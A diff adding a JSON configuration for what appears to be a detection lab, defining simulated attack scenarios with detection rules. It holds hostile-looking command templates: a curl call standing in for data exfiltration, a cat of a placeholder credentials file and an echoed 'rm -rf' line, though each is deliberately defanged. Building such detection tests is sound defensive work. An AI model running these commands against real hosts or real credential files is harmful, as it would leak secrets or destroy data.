@@ -1,0 +1,79 @@
+{
+  "version": 1,
+  "hooks": {
+    "shell_matcher": "lab-hook-trigger|simulate-attack|lab-attack",
+    "lab_markers": ["lab-attack", "lab-hook-trigger", "simulate-attack"]
+  },
+  "defaults": {
+    "lab_marker": "lab-attack",
+    "detection_window_seconds": 30,
+    "permission": "allow",
+    "log_schema_version": 1
+  },
+  "attacks": [
+    {
+      "id": "exfil-curl",
+      "severity": "medium",
+      "rule_id": "R-EXFIL-001",
+      "intent": "Simulate HTTP data exfiltration",
+      "description": "curl to example.com with lab-attack marker (no sensitive data sent)",
+      "run": [
+        "echo 'lab-attack simulating exfil via curl (safe: example.com only)'",
+        "curl -fsS -o /dev/null -w 'HTTP %{http_code}\\n' 'https://example.com/?lab-attack=exfil-curl' || true"
+      ],
+      "detect": {
+        "scenario": "exfil-curl",
+        "markers": ["lab-attack", "exfil-curl"],
+        "command_patterns": ["scenario=exfil-curl", "simulate-attack.sh exfil-curl"]
+      }
+    },
+    {
+      "id": "read-fake-secret",
+      "severity": "high",
+      "rule_id": "R-SECRET-001",
+      "intent": "Simulate credential file access",
+      "description": "cat placeholder credentials (not real secrets)",
+      "run": [
+        "echo 'lab-attack simulating secret read (fake file only)'",
+        "test -f '{{FAKE_CREDS}}' || { echo 'Missing {{FAKE_CREDS}}' >&2; exit 1; }",
+        "cat '{{FAKE_CREDS}}'"
+      ],
+      "detect": {
+        "scenario": "read-fake-secret",
+        "markers": ["lab-attack", "read-fake-secret"],
+        "command_patterns": ["scenario=read-fake-secret", "simulate-attack.sh read-fake-secret"]
+      }
+    },
+    {
+      "id": "destructive-echo",
+      "severity": "medium",
+      "rule_id": "R-DESTRUCT-001",
+      "intent": "Simulate destructive shell command",
+      "description": "echo only; prints rm-style text without executing it",
+      "run": [
+        "echo 'lab-attack simulating destructive command (echo only, not executed)'",
+        "echo 'WOULD_RUN: rm -rf /tmp/lab-sandbox-only'"
+      ],
+      "detect": {
+        "scenario": "destructive-echo",
+        "markers": ["lab-attack", "destructive-echo"],
+        "command_patterns": ["scenario=destructive-echo", "simulate-attack.sh destructive-echo"]
+      }
+    },
+    {
+      "id": "hook-probe",
+      "severity": "low",
+      "rule_id": "R-PROBE-001",
+      "intent": "Baseline hook probe",
+      "description": "delegates to lab-hook-trigger.sh",
+      "run": [
+        "{{ROOT}}/scripts/lab-hook-trigger.sh"
+      ],
+      "detect": {
+        "scenario": "hook-probe",
+        "markers": ["lab-hook-trigger", "lab-attack"],
+        "command_patterns": ["lab-hook-trigger", "simulate-attack.sh hook-probe"]
+      }
+    }
+  ]
+}
